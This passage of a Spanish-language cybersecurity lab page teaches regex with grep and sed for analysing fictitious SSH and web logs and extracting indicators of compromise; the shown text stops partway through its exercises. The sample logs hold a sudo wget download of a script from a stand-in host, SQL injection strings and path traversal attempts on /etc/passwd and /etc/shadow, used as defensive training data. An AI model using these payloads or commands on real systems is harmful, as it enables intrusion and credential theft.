@@ -1,0 +1,205 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<title>Práctica 12: Linux, expresiones regulares para analizar logs e IOC</title>
+<style>
+:root{--bg:#f4f1ec;--panel:#fffdf9;--ink:#1d2328;--mute:#5d666e;--line:#d9d3c8;--acc:#0d6b66;--ok:#1b6e3a;--code:#ebe6dc;--hi:#fff1c2;
+box-sizing:border-box;padding-top:env(safe-area-inset-top,0px);padding-bottom:env(safe-area-inset-bottom,0px)}
+@media (prefers-color-scheme:dark){:root:not([data-theme="light"]){--bg:#14181b;--panel:#1c2226;--ink:#e8ecee;--mute:#9aa6ad;--line:#2f3a40;--acc:#5fd3c8;--ok:#7ddc9b;--code:#0f1315;--hi:#3a3516;color-scheme:dark}}
+:root[data-theme="dark"]{--bg:#14181b;--panel:#1c2226;--ink:#e8ecee;--mute:#9aa6ad;--line:#2f3a40;--acc:#5fd3c8;--ok:#7ddc9b;--code:#0f1315;--hi:#3a3516;color-scheme:dark}
+html{scroll-padding-top:env(safe-area-inset-top,0px)}
+body::before{content:"";position:fixed;inset:0 0 auto;height:env(safe-area-inset-top,0px);background:var(--bg);z-index:10}
+*{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--ink);font:17px/1.6 Georgia,"Iowan Old Style",serif}
+main{max-width:800px;margin:0 auto;padding:22px 16px 70px}
+h1{font-size:1.7rem;line-height:1.2;margin:0 0 8px}
+h2{font-size:1.3rem;margin:34px 0 6px}
+h3{font-size:1.05rem;margin:0 0 6px;font-family:system-ui,sans-serif}
+p{margin:0 0 10px}
+a{color:var(--acc)}
+.mute{color:var(--mute)}
+code{font-family:Consolas,Menlo,monospace;font-size:.86em;background:var(--code);padding:1px 5px;overflow-wrap:anywhere}
+.note{background:var(--hi);padding:10px 14px;margin:14px 0;font-size:.95rem}
+.bar{position:sticky;top:env(safe-area-inset-top,0px);background:var(--bg);padding:8px 0;z-index:5;display:flex;gap:12px;align-items:center;font:.9rem system-ui,sans-serif;border-bottom:1px solid var(--line)}
+.prog{flex:1;height:8px;background:var(--line)}.prog i{display:block;height:100%;width:0;background:var(--acc);transition:width .3s}
+summary:focus-visible,textarea:focus-visible,input:focus-visible{outline:3px solid #d99a00;outline-offset:2px}
+.step{background:var(--panel);border:1px solid var(--line);padding:16px;margin:14px 0}
+.step.done{border-left:5px solid var(--ok)}
+.why{color:var(--mute);font-size:.95rem}
+ol{padding-left:22px;margin:8px 0}li{margin:4px 0}
+.q{border-left:3px solid var(--acc);padding-left:12px;margin:12px 0;font-weight:600}
+textarea{width:100%;min-height:64px;padding:8px;background:var(--code);color:var(--ink);border:1px solid var(--line);font:.92rem Consolas,Menlo,monospace}
+details{margin:8px 0}summary{cursor:pointer;color:var(--acc);font:600 .92rem system-ui,sans-serif}
+details div{padding:8px 0 0;font-size:.95rem}
+label.chk{display:block;margin-top:10px;font:.92rem system-ui,sans-serif;cursor:pointer}
+pre{background:var(--code);padding:12px;overflow-x:auto;font:.84rem/1.5 Consolas,Menlo,monospace;margin:10px 0;border:1px solid var(--line)}
+.cs{width:100%;border-collapse:collapse;font:.88rem system-ui,sans-serif;margin:10px 0}.cs td,.cs th{border:1px solid var(--line);padding:6px 8px;text-align:left;vertical-align:top}.cs td:first-child{font-family:Consolas,Menlo,monospace}
+.tw{overflow-x:auto}
+</style>
+</head>
+<body>
+<main>
+<h1>Práctica 12. Linux: expresiones regulares para analizar logs e IOC</h1>
+<p class="mute">Una expresión regular (regex) es un patrón que describe qué texto buscas. Los analistas las usan a diario: para filtrar logs con <code>grep</code>, extraer indicadores de compromiso (IOC) de un informe, escribir reglas de un SIEM o de un IDS (Snort y Suricata admiten PCRE) y preparar datos para un informe. Aquí las aprendes sobre logs ficticios de un servidor atacado y terminas reconstruyendo el incidente.</p>
+
+<div class="note"><b>Antes de empezar.</b> Necesitas una VM Ubuntu o Debian limpia (restaurada desde «base-limpia») o la VM de Cisco «Cybersecurity LabVM Workstation». No necesitas red ni instalar nada: <code>grep</code> y <code>sed</code> vienen de serie. Todos los datos son ficticios y usan direcciones IP y dominios reservados para documentación (192.0.2.x, 198.51.100.x, 203.0.113.x y <code>.example</code>). Escribe a mano los comandos de los pasos; solo el bloque que crea los ficheros de la Parte 0 se puede copiar. Basada en los conceptos de <a href="https://sio2sio2.github.io/doc-linux/02.conbas/10.texto/01.regex.html">Expresiones regulares (Linuxnomicón)</a>, aplicados al trabajo de un analista.</div>
+
+<div class="bar"><span id="sc">0 / 0 pasos</span><div class="prog"><i id="pb"></i></div></div>
+<div id="root"></div>
+
+<h2>Si algo no funciona</h2>
+<div class="tw"><table class="cs"><tr><th>Síntoma</th><th>Causa probable y solución</th></tr>
+<tr><td>grep no encuentra nada que sí está</td><td>Revisa mayúsculas (añade <code>-i</code>), espacios dobles (<code>Dec  3</code> lleva dos) y comillas. Usa comillas simples <code>'...'</code> para que la shell no toque <code>$</code>, <code>*</code> ni <code>\</code>.</td></tr>
+<tr><td>Los ficheros salen distintos o con menos líneas</td><td>Se cortó algo al copiar el bloque de la Parte 0. Comprueba con <code>wc -l ~/p12-regex/*</code> (15, 15 y 10). Si no coincide, borra la carpeta y vuelve a copiar el bloque entero.</td></tr>
+<tr><td>No puedo pegar en la VM</td><td>Activa el portapapeles compartido en VirtualBox (menú Dispositivos &gt; Portapapeles compartido &gt; Bidireccional) o abre esta página con el navegador de la propia VM. En VMware Workstation: VM &gt; Settings &gt; Options &gt; Guest Isolation &gt; activar copiar y pegar. Orientativo: los menús cambian según la versión.</td></tr>
+<tr><td>«character class syntax is [[:space:]]»</td><td>Las clases POSIX van dentro de otros corchetes: <code>[[:digit:]]</code>, no <code>[:digit:]</code>.</td></tr>
+<tr><td><code>\d</code> no encuentra dígitos</td><td><code>\d</code> solo existe en PCRE (<code>grep -P</code>). Con <code>grep</code> o <code>grep -E</code> usa <code>[0-9]</code> o <code>[[:digit:]]</code>.</td></tr>
+<tr><td>«grep: support for the -P option is not compiled»</td><td>Tu grep no trae PCRE. Usa la alternativa con <code>-oE</code> que da el paso 5.1.</td></tr>
+<tr><td>sed: «unknown option to s'»</td><td>Hay una <code>/</code> sin escapar dentro del patrón o falta una comilla. Revisa que el comando sea <code>s/PATRÓN/SUSTITUTO/</code>.</td></tr>
+</table></div>
+
+<h2>Chuleta de expresiones regulares</h2>
+<div class="tw"><table class="cs"><tr><th>Patrón</th><th>Significado</th></tr>
+<tr><td>.</td><td>Un carácter cualquiera</td></tr>
+<tr><td>\.</td><td>Un punto literal (el escape quita el significado especial)</td></tr>
+<tr><td>^ y $</td><td>Inicio y final de línea</td></tr>
+<tr><td>* + ?</td><td>0 o más, 1 o más, 0 o 1 veces lo anterior</td></tr>
+<tr><td>{3} {1,3}</td><td>Exactamente 3 veces; entre 1 y 3 veces</td></tr>
+<tr><td>[abc] [0-9] [^ ]</td><td>Un carácter de la lista; un dígito; cualquiera menos un espacio</td></tr>
+<tr><td>[[:digit:]] [[:alpha:]] [[:alnum:]]</td><td>Clases POSIX: dígito, letra, letra o dígito</td></tr>
+<tr><td>(a|b)</td><td>Grupo con alternativa: a o b</td></tr>
+<tr><td>\b</td><td>Límite de palabra</td></tr>
+<tr><td>\1 \2</td><td>Lo que capturó el grupo 1 o 2 (en sed, en el sustituto)</td></tr>
+<tr><td>(?&lt;=X) \K \d</td><td>Solo PCRE (<code>grep -P</code>): «precedido de X», «olvida lo anterior», dígito</td></tr>
+<tr><td>grep -E / -P / -F</td><td>ERE (extendidas) / PCRE (Perl) / texto literal, sin regex</td></tr>
+<tr><td>grep -o -c -i -v -n -w</td><td>Solo lo encontrado / contar / sin distinguir mayúsculas / invertir / número de línea / palabra completa</td></tr>
+<tr><td>sed -E 's/A/B/g'</td><td>Sustituir A por B en todas las apariciones de cada línea</td></tr>
+</table></div>
+
+<h2>Plantilla: informe del incidente</h2>
+<p class="mute">Rellénala en la Parte 6.</p>
+<textarea id="tpl" style="min-height:260px" aria-label="Plantilla de informe">Resumen (2 líneas):
+IP atacante principal y otras IP implicadas:
+Cuentas atacadas / cuenta comprometida:
+Línea temporal (hora: qué pasó):
+IOC (IP, URL, hashes):
+Expresiones regulares que usé:
+Acciones recomendadas (en orden):
+Regla de alerta propuesta (regex):</textarea>
+</main>
+
+<script>
+var P=[
+{t:`Parte 0. Preparar el laboratorio`,intro:`<p><b>Máquina limpia.</b> Esta práctica es independiente: no necesita ninguna otra. Restaura la instantánea «base-limpia» de una VM Ubuntu o Debian recién instalada (si usas la VM de Cisco, «base-limpia» es esa VM tal como te la entregan: crea la instantánea antes de tocar nada) y haz después una instantánea intermedia llamada «antes-de-esta-practica». Todo ocurre en una carpeta de tu usuario, así que no cambias nada del sistema.</p><p><b>Tres sabores de regex.</b> <b>BRE</b> (básicas, lo que usan <code>grep</code> y <code>sed</code> por defecto) obligan a escapar <code>+ ? | ( ) { }</code> para que sean especiales. <b>ERE</b> (extendidas, <code>grep -E</code> y <code>sed -E</code>) los entienden sin escapar: son las que usarás casi siempre. <b>PCRE</b> (estilo Perl, <code>grep -P</code>) añaden atajos como <code>\\d</code> o mirar alrededor sin consumir texto, y son las que usan muchas herramientas de seguridad.</p><p><b>Crea los datos.</b> Este bloque sí puedes copiarlo y pegarlo en la terminal de la VM. Crea tres ficheros ficticios: <code>auth.log</code> (accesos SSH y sudo de un servidor), <code>access.log</code> (peticiones a su web) e <code>ioc.txt</code> (un informe de amenaza con indicadores).</p><pre>mkdir -p ~/p12-regex &amp;&amp; cd ~/p12-regex
+
+cat &gt; auth.log &lt;&lt; 'EOF'
+Dec  3 09:12:01 srv01 sshd[2101]: Failed password for invalid user admin from 203.0.113.45 port 51122 ssh2
+Dec  3 09:12:03 srv01 sshd[2101]: Failed password for invalid user admin from 203.0.113.45 port 51124 ssh2
+Dec  3 09:12:05 srv01 sshd[2103]: Failed password for root from 203.0.113.45 port 51130 ssh2
+Dec  3 09:12:07 srv01 sshd[2103]: Failed password for root from 203.0.113.45 port 51132 ssh2
+Dec  3 09:12:09 srv01 sshd[2105]: Failed password for invalid user test from 203.0.113.45 port 51140 ssh2
+Dec  3 09:13:15 srv01 sshd[2110]: Failed password for invalid user oracle from 198.51.100.7 port 40022 ssh2
+Dec  3 09:13:18 srv01 sshd[2110]: Failed password for invalid user oracle from 198.51.100.7 port 40024 ssh2
+Dec  3 09:14:02 srv01 sshd[2120]: Accepted publickey for ana from 192.168.1.20 port 50500 ssh2
+Dec  3 09:20:11 srv01 sshd[2130]: Failed password for pedro from 203.0.113.45 port 51200 ssh2
+Dec  3 09:20:14 srv01 sshd[2130]: Failed password for pedro from 203.0.113.45 port 51202 ssh2
+Dec  3 09:20:17 srv01 sshd[2130]: Accepted password for pedro from 203.0.113.45 port 51204 ssh2
+Dec  3 09:21:00 srv01 sudo:    pedro : TTY=pts/1 ; PWD=/home/pedro ; USER=root ; COMMAND=/usr/bin/wget http://198.51.100.99/x.sh
+Dec  3 09:21:30 srv01 sudo:    pedro : TTY=pts/1 ; PWD=/home/pedro ; USER=root ; COMMAND=/usr/bin/crontab -e
+Dec  3 10:02:44 srv01 CRON[2201]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  3 10:05:12 srv01 sshd[2210]: Failed password for invalid user guest from 192.0.2.300 port 41000 ssh2
+EOF
+
+cat &gt; access.log &lt;&lt; 'EOF'
+192.168.1.20 - - [03/Dec/2026:09:30:01 +0100] "GET /index.html HTTP/1.1" 200 1043 "-" "Mozilla/5.0 (X11; Linux x86_64)"
+192.168.1.20 - - [03/Dec/2026:09:30:02 +0100] "GET /css/estilo.css HTTP/1.1" 200 520 "http://intranet.example/" "Mozilla/5.0 (X11; Linux x86_64)"
+203.0.113.45 - - [03/Dec/2026:09:31:00 +0100] "GET /wp-login.php HTTP/1.1" 404 196 "-" "Nikto/2.5.0"
+203.0.113.45 - - [03/Dec/2026:09:31:01 +0100] "GET /.env HTTP/1.1" 404 196 "-" "Nikto/2.5.0"
+203.0.113.45 - - [03/Dec/2026:09:31:01 +0100] "GET /phpmyadmin/ HTTP/1.1" 404 196 "-" "Nikto/2.5.0"
+203.0.113.45 - - [03/Dec/2026:09:31:02 +0100] "GET /admin/ HTTP/1.1" 404 196 "-" "Nikto/2.5.0"
+203.0.113.45 - - [03/Dec/2026:09:31:02 +0100] "GET /backup.zip HTTP/1.1" 404 196 "-" "Nikto/2.5.0"
+198.51.100.7 - - [03/Dec/2026:09:35:10 +0100] "GET /productos.php?id=1%20UNION%20SELECT%20usuario,clave%20FROM%20usuarios HTTP/1.1" 500 310 "-" "sqlmap/1.7.2"
+198.51.100.7 - - [03/Dec/2026:09:35:12 +0100] "GET /login.php?user=admin%27%20OR%20%271%27%3D%271 HTTP/1.1" 200 812 "-" "sqlmap/1.7.2"
+198.51.100.7 - - [03/Dec/2026:09:36:40 +0100] "GET /descargar.php?f=../../../../etc/passwd HTTP/1.1" 403 199 "-" "curl/7.81.0"
+198.51.100.7 - - [03/Dec/2026:09:36:41 +0100] "GET /descargar.php?f=%2e%2e%2f%2e%2e%2fetc%2fshadow HTTP/1.1" 403 199 "-" "curl/7.81.0"
+192.0.2.10 - - [03/Dec/2026:09:40:00 +0100] "POST /login.php HTTP/1.1" 401 95 "-" "python-requests/2.31.0"
+192.0.2.10 - - [03/Dec/2026:09:40:01 +0100] "POST /login.php HTTP/1.1" 401 95 "-" "python-requests/2.31.0"
+192.0.2.10 - - [03/Dec/2026:09:40:02 +0100] "POST /login.php HTTP/1.1" 401 95 "-" "python-requests/2.31.0"
+192.168.1.20 - - [03/Dec/2026:09:45:30 +0100] "GET /informes/2026.pdf HTTP/1.1" 200 88412 "-" "Mozilla/5.0 (X11; Linux x86_64)"
+EOF
+
+cat &gt; ioc.txt &lt;&lt; 'EOF'
+Informe de amenaza (ficticio): campaña FacturaFalsa
+Remitentes: facturacion@pagos-seguros.example, soporte.it@micorreo.example
+Responder a: j.perez+ventas@empresa.example
+Descarga: hxxp://198.51.100[.]99/x.sh
+Panel C2: hxxps://update-check[.]example/api/beacon
+Muestra MD5: 9c9ac9032a667891a4abf4c6d4221a7e
+Muestra SHA256: 9273b84f2b2082730c501d101b9134c5285fc0988b491d678c06522c2fdbabf1
+Script x.sh SHA256: 7d73a2e171e0e9bdf9105b2156819116b23f25bbd6148c700007d91f901b7274
+Contacto del CERT: cert@csirt.example
+Nota: la versión 2.0.1.5 del agente no está afectada.
+EOF</pre>`,steps:[
+{t:`0.1 Comprobar los ficheros`,why:`Si los datos no son exactos, las respuestas no coincidirán.`,d:[`Ejecuta <code>cd ~/p12-regex</code>.`,`Ejecuta <code>wc -l auth.log access.log ioc.txt</code>.`,`Mira el principio de uno: <code>head -n 3 auth.log</code>.`],q:`¿Cuántas líneas tiene cada fichero?`,a:`15 (auth.log), 15 (access.log) y 10 (ioc.txt): 40 en total. Si no coincide, algo se cortó al pegar: borra la carpeta con <code>rm -r ~/p12-regex</code> y vuelve a pegar el bloque entero. A partir de aquí trabaja siempre dentro de <code>~/p12-regex</code>.`}
+]},
+
+{t:`Parte 1. Lo básico: texto literal, el punto y las anclas`,intro:`<p>La mayoría de caracteres se buscan tal cual. Unos pocos (los <b>metacaracteres</b>, como <code>. ^ $ * [ ]</code>) tienen un significado especial. Entender cuáles son evita la mitad de los errores.</p>`,steps:[
+{t:`1.1 Buscar un texto literal`,why:`Es el uso más frecuente: filtrar las líneas que te interesan de un log enorme.`,d:[`Ejecuta <code>grep "Failed password" auth.log</code>.`,`Cuéntalas: <code>grep -c "Failed password" auth.log</code>.`,`Prueba en minúsculas: <code>grep -c "failed password" auth.log</code> y después <code>grep -ci "failed password" auth.log</code>.`],q:`¿Cuántos fallos de contraseña hay y por qué la versión en minúsculas da 0 hasta que añades -i?`,a:`10. grep distingue mayúsculas de minúsculas: «failed» no es «Failed». La opción <code>-i</code> ignora esa diferencia. <code>-c</code> cuenta líneas en lugar de mostrarlas, lo que viene bien para medir el volumen de un ataque.`},
+{t:`1.2 El punto y el escape`,why:`Un punto sin escapar en una IP o en un nombre de fichero es un fallo clásico que da falsos positivos.`,d:[`Ejecuta <code>echo "x.sh xash x-sh" | grep -o "x.sh"</code>.`,`Ahora escapa el punto: <code>echo "x.sh xash x-sh" | grep -o "x\\.sh"</code>.`],q:`¿Por qué el primero encuentra tres palabras y el segundo solo una?`,a:`En una regex el punto significa «un carácter cualquiera», así que <code>x.sh</code> coincide con x.sh, xash y x-sh. Con <code>\\.</code> el punto vuelve a ser un punto literal. <code>-o</code> muestra solo el trozo encontrado, no la línea entera. Cuando busques una IP, escapa los puntos: <code>203\\.0\\.113\\.45</code>. Si no quieres ninguna regex, <code>grep -F</code> busca el texto tal cual.`},
+{t:`1.3 Anclas: principio y final de línea`,why:`Fijar dónde empieza o acaba el patrón elimina coincidencias en sitios que no te interesan.`,d:[`Líneas que terminan en ssh2: <code>grep -c 'ssh2$' auth.log</code>.`,`Líneas de las 10:xx: <code>grep -E '^Dec +3 10:' auth.log</code>.`,`Compara con <code>grep '^Dec 3' auth.log | wc -l</code>.`],q:`¿Qué devuelve cada comando y por qué el último da 0?`,a:`12 líneas acaban en ssh2 (los 10 fallos y los 2 accesos aceptados). Hay 2 líneas de las 10:xx (la de CRON y el fallo desde 192.0.2.300). La última da 0 porque syslog rellena el día con un espacio extra («Dec  3», con dos espacios). <code>^</code> ancla al inicio, <code>$</code> al final, y <code> +</code> (un espacio seguido de +) significa «uno o más espacios», así que funciona con uno o con dos.`}
+]},
+
+{t:`Parte 2. Cuantificadores, clases y grupos`,intro:`<p>Con las <b>ERE</b> (<code>grep -E</code>) describes la forma del texto: cuántas veces se repite algo (<code>{1,3}</code>, <code>+</code>, <code>?</code>), qué caracteres valen (<code>[0-9]</code>, <code>[^ ]</code>) y qué opciones hay (<code>(a|b)</code>).</p>`,steps:[
+{t:`2.1 Extraer y contar IPs`,why:`«¿Desde qué IP vienen los ataques?» es la primera pregunta de casi cualquier análisis.`,d:[`Ejecuta <code>grep -oE '[0-9]{1,3}(\\.[0-9]{1,3}){3}' auth.log | sort | uniq -c | sort -rn</code>.`,`Mira la misma regex en BRE: <code>grep -o '[0-9]\\{1,3\\}\\(\\.[0-9]\\{1,3\\}\\)\\{3\\}' auth.log | sort -u</code>.`],q:`¿Qué IP aparece más veces? ¿Hay alguna que no sea una IP válida?`,a:`203.0.113.45, con 8 apariciones. 192.0.2.300 no es válida, porque un octeto va de 0 a 255: la regex comprueba la <b>forma</b> (1-3 dígitos, punto, cuatro veces), no el <b>valor</b>. Un dato así en un log merece una revisión, porque puede ser un error o un registro manipulado. La versión BRE hace lo mismo pero con escapes en <code>{ } ( )</code>: por eso casi siempre se usa <code>-E</code>. La tubería <code>sort | uniq -c | sort -rn</code> cuenta las repeticiones y las ordena de mayor a menor.`},
+{t:`2.2 Grupos, opcionales y referencias`,why:`Extraer un campo concreto (el usuario atacado) convierte un log en una lista accionable.`,d:[`Ejecuta <code>grep -E 'Failed password for (invalid user )?[a-z0-9]+ from' auth.log | wc -l</code>.`,`Extrae solo el usuario con sed: <code>sed -nE 's/.*Failed password for (invalid user )?([a-z0-9]+) from.*/\\2/p' auth.log | sort | uniq -c | sort -rn</code>.`],q:`¿Qué usuarios se intentaron y cuáles de ellos existen de verdad en el servidor?`,a:`root, pedro, oracle y admin (2 intentos cada uno), test y guest (1). Los que llevan «invalid user» (admin, test, oracle y guest) no existen: son nombres de un diccionario típico. root y pedro sí existen, y pedro es el que preocupa. En la regex, <code>(invalid user )?</code> es un grupo opcional (el ? lo hace aparecer 0 o 1 veces), y <code>\\2</code> devuelve lo que capturó el segundo paréntesis. <code>sed -n ... /p</code> imprime solo las líneas en las que hubo sustitución.`},
+{t:`2.3 Listas y negación`,why:`<code>[^ ]+</code> («todo hasta el siguiente espacio») es el comodín más útil para recortar campos.`,d:[`Ejecuta <code>grep -oE '"(GET|POST) [^ ]+' access.log</code>.`],q:`¿Qué significa [^ ]+ y qué rutas te parecen sospechosas?`,a:`<code>[^ ]</code> es «cualquier carácter que no sea un espacio» y el + lo repite, así que captura la ruta completa hasta el espacio anterior a HTTP/1.1. <code>(GET|POST)</code> acepta un método u otro. Sospechosas: /wp-login.php, /.env, /phpmyadmin/, /admin/ y /backup.zip (rutas típicas de un escaneo), las de productos.php y login.php con UNION, SELECT y comillas codificadas, y las de descargar.php con ../ (o su versión codificada).`},
+{t:`2.4 Invertir y encadenar`,why:`A veces es más fácil quitar lo normal y quedarte con lo raro.`,d:[`Ejecuta <code>grep -viE 'mozilla' access.log | grep -oE '"[^"]+"$' | sort | uniq -c | sort -rn</code>.`],q:`¿Qué herramientas aparecen como User-Agent y por qué no basta con fiarse de este campo?`,a:`Nikto (5 peticiones), python-requests (3), sqlmap (2) y curl (2). <code>-v</code> invierte la búsqueda (líneas que no contienen mozilla) y <code>'"[^"]+"$'</code> recorta el último campo entre comillas. El User-Agent lo escribe el cliente: un atacante cuidadoso se hace pasar por un navegador. Aquí ayuda porque las herramientas se identifican, pero en un incidente real se combina con IP, rutas, horas y códigos de respuesta.`}
+]},
+
+{t:`Parte 3. Detectar ataques web`,intro:`<p>En un log web, los parámetros llegan <b>codificados en URL</b>: <code>%20</code> es un espacio, <code>%27</code> una comilla simple, <code>%3D</code> un signo igual y <code>%2e</code> y <code>%2f</code> son el punto y la barra. Una buena regex tiene en cuenta las dos formas.</p>`,steps:[
+{t:`3.1 Inyección SQL`,why:`La inyección SQL sigue en la lista OWASP Top 10, y reconocerla en un log es una tarea típica de SOC.`,d:[`Ejecuta <code>grep -iE 'union(%20|\\+| )+select|%27|%3d' access.log</code>.`],q:`¿Cuántas peticiones salen, qué hace cada parte de la regex y cuál te preocupa más?`,a:`2, ambas de 198.51.100.7 con sqlmap. <code>union(%20|\\+| )+select</code> busca UNION y SELECT separados por espacios escritos de cualquiera de sus tres formas (%20, + o espacio real). <code>%27</code> es la comilla del clásico <code>' OR '1'='1</code> y <code>%3d</code> el igual. <code>-i</code> hace que valga %3D o %3d. Preocupa más la de login.php, porque respondió <b>200</b>: puede que la inyección funcionara. La de productos.php dio 500, un error del servidor que también delata que la consulta se rompió.`},
+{t:`3.2 Path traversal (salirse de la carpeta)`,why:`Los atacantes codifican la carga para esquivar filtros que solo buscan el texto literal.`,d:[`Ejecuta <code>grep -E '\\.\\./' access.log</code>.`,`Ahora incluye la forma codificada: <code>grep -iE '(\\.\\.|%2e%2e)(/|%2f)' access.log</code>.`],q:`¿Por qué el segundo comando encuentra una línea más y qué ficheros intentaban leer?`,a:`El primero solo ve <code>../</code> en claro. El segundo acepta también <code>%2e%2e%2f</code>, que el servidor decodifica como ../. Intentaban leer /etc/passwd (usuarios) y /etc/shadow (hashes de contraseñas). Las dos respondieron <b>403</b> (prohibido): parece que se bloquearon, pero hay que anotarlo igualmente. Una regla de detección que no contemple la codificación es fácil de evadir.`},
+{t:`3.3 Contar por código de respuesta`,why:`Muchos errores 4xx seguidos desde una misma IP son la huella de un escaneo o de fuerza bruta.`,d:[`Ejecuta <code>grep -oE '" [0-9]{3} ' access.log | sort | uniq -c | sort -rn</code>.`,`Atribúyelos a cada IP: <code>grep -E '" 40[0-9] ' access.log | grep -oE '^[0-9.]+' | sort | uniq -c | sort -rn</code>.`],q:`¿Qué IP acumula más errores y qué indica cada patrón (404, 401, 403)?`,a:`203.0.113.45, con 5 respuestas 404: es Nikto buscando rutas que no existen (descubrimiento de contenido). 192.0.2.10, con 3 respuestas 401 a POST /login.php: fuerza bruta contra el formulario de acceso. 198.51.100.7, con 2 respuestas 403: path traversal bloqueado. El patrón <code>'" [0-9]{3} '</code> se apoya en la comilla y los espacios que rodean el código en el formato de log combinado, para no confundirlo con otros números.`}
+]},
+
+{t:`Parte 4. Extraer IOC de un informe`,intro:`<p>Los informes de amenazas traen IOC mezclados con texto. Una regex bien hecha los extrae para cargarlos en un SIEM o en un cortafuegos; una regex floja mete basura o se deja datos.</p>`,steps:[
+{t:`4.1 Direcciones de correo`,why:`Los remitentes de una campaña de phishing se bloquean en la pasarela de correo.`,d:[`Ejecuta <code>grep -oE '[[:alnum:]._%+-]+@[[:alnum:].-]+\\.[[:alpha:]]{2,}' ioc.txt</code>.`],q:`¿Cuántos correos salen y por qué la lista de antes de la @ incluye el punto y el +?`,a:`4: facturacion@pagos-seguros.example, soporte.it@micorreo.example, j.perez+ventas@empresa.example y cert@csirt.example. Este último es el contacto del CERT, no un IOC: una regex no entiende el contexto, eso lo decides tú. Los nombres de correo pueden llevar punto, guion o + (j.perez+ventas). Sin ellos en la lista, la regex cortaría la dirección. <code>[[:alpha:]]{2,}</code> exige un dominio final de al menos 2 letras.`},
+{t:`4.2 Hashes y límites de palabra`,why:`MD5 tiene 32 caracteres hexadecimales y SHA-256 tiene 64; si no delimitas, confundes uno con otro.`,d:[`Ejecuta <code>grep -oE '[0-9a-fA-F]{32}' ioc.txt</code>.`,`Ahora con límites de palabra: <code>grep -oE '\\b[0-9a-fA-F]{32}\\b' ioc.txt</code>.`,`Y los SHA-256: <code>grep -oE '\\b[0-9a-fA-F]{64}\\b' ioc.txt</code>.`],q:`¿Por qué el primer comando devuelve 5 resultados si solo hay un MD5?`,a:`Sin límites, la regex trocea cada SHA-256 (64 caracteres) en dos bloques de 32 que también encajan: 1 MD5 real + 4 trozos falsos. <code>\\b</code> (límite de palabra) obliga a que antes y después no haya otra letra ni otro dígito, así que solo queda el MD5 auténtico (9c9ac903…). El tercer comando saca los 2 SHA-256 completos. <code>grep -ow</code> consigue lo mismo que <code>\\b</code>.`},
+{t:`4.3 Falsos positivos y datos «desactivados»`,why:`Saber qué no detecta tu regex es tan importante como saber qué detecta.`,d:[`Busca IPs en el informe: <code>grep -oE '[0-9]{1,3}(\\.[0-9]{1,3}){3}' ioc.txt</code>.`],q:`¿Qué devuelve? ¿Es una IP? ¿Por qué no aparece 198.51.100.99, que sí está en el informe?`,a:`Devuelve 2.0.1.5, que es un número de versión, no una IP: un <b>falso positivo</b>. 198.51.100.99 no aparece porque está <b>desactivada (defanged)</b>: escrita como <code>198.51.100[.]99</code>, con el punto entre corchetes, y la URL empieza por hxxp. Los informes lo hacen para que nadie la abra por error y para que no se convierta en un enlace. Una <b>falsa negativa</b> así es más peligrosa que un falso positivo, porque te deja un IOC sin bloquear.`},
+{t:`4.4 Reactivar y desactivar con sed`,why:`Para buscar un IOC en tus logs necesitas su forma real; para compartirlo, la forma desactivada.`,d:[`Reactiva (refang) las URLs del informe: <code>grep -oE 'hxxps?://[^ ]+' ioc.txt | sed -E 's/^hxxp/http/; s/\\[\\.\\]/./g'</code>.`,`Desactiva (defang) una URL para un informe: <code>echo 'http://198.51.100.99/x.sh' | sed -E 's/^http/hxxp/; s/\\./[.]/g'</code>.`],q:`¿Qué hace cada sustitución de sed y cuándo usarías cada versión?`,a:`<code>s/^hxxp/http/</code> cambia hxxp por http al principio, y <code>hxxps?</code> en grep acepta hxxp y hxxps (la s es opcional). <code>s/\\[\\.\\]/./g</code> cambia cada [.] por un punto: los corchetes y el punto se escapan porque son metacaracteres, y la g aplica el cambio a todas las apariciones de la línea. La versión reactivada sirve para buscar en logs o cargar en un bloqueo; nunca para abrirla en el navegador. La desactivada es la que pegas en correos, tickets o informes.`}
+]},
+
+{t:`Parte 5. PCRE y sed para preparar informes`,intro:`<p><b>PCRE</b> (<code>grep -P</code>) añade herramientas que ERE no tiene. Las más útiles para un analista: <code>(?&lt;=X)</code> («va precedido de X, pero no lo incluyas»), <code>\\K</code> («olvida lo que llevas encontrado») y atajos como <code>\\d</code> (dígito).</p>`,steps:[
+{t:`5.1 Quedarse solo con el dato`,why:`Muchas veces quieres el valor sin la etiqueta que lo precede, listo para pegarlo en otra herramienta.`,d:[`Comandos ejecutados con sudo: <code>grep -oP '(?&lt;=COMMAND=).*' auth.log</code>.`,`IPs de origen de SSH: <code>grep -oP 'from \\K[0-9.]+' auth.log | sort -u</code>.`,`Compara con ERE: <code>grep -oE 'COMMAND=.*' auth.log</code>.`],q:`¿Qué comandos ejecutó alguien con sudo y qué diferencia hay entre la versión -P y la -E?`,a:`<code>/usr/bin/wget http://198.51.100.99/x.sh</code> (descargar un script) y <code>/usr/bin/crontab -e</code> (editar las tareas programadas, una forma típica de persistencia). Con -P sale solo el valor; con -E sale también «COMMAND=». El lookbehind <code>(?&lt;=COMMAND=)</code> comprueba que el texto esté ahí sin incluirlo en el resultado, y <code>\\K</code> hace algo parecido. Si tu grep no admite -P, la versión -E es una alternativa válida. Recuerda que <code>\\d</code> solo significa «dígito» con -P.`},
+{t:`5.2 Anonimizar sin tocar la evidencia`,why:`Un informe que sale del equipo de seguridad no debería exponer IPs completas, y el log original no se toca nunca.`,d:[`Genera una copia anonimizada: <code>sed -E 's/([0-9]{1,3}\\.[0-9]{1,3})\\.[0-9]{1,3}\\.[0-9]{1,3}/\\1.x.x/g' auth.log &gt; auth-anonimo.log</code>.`,`Mírala: <code>head -n 3 auth-anonimo.log</code>.`,`Compara las huellas: <code>sha256sum auth.log auth-anonimo.log</code>.`],q:`¿Cómo quedan las IPs y por qué no se usa sed -i sobre auth.log?`,a:`Quedan como 203.0.x.x: el grupo <code>( )</code> captura los dos primeros octetos y <code>\\1</code> los vuelve a escribir seguidos de .x.x. <code>sed -i</code> modificaría el fichero original, y un log es <b>evidencia</b>: alterarlo rompe la cadena de custodia y ya no podrías demostrar qué pasó. Por eso se escribe la salida en otro fichero con &gt;. Las huellas SHA-256 son distintas, y si guardaste la de auth.log al principio de un caso, puedes probar que el original sigue intacto.`}
+]},
+
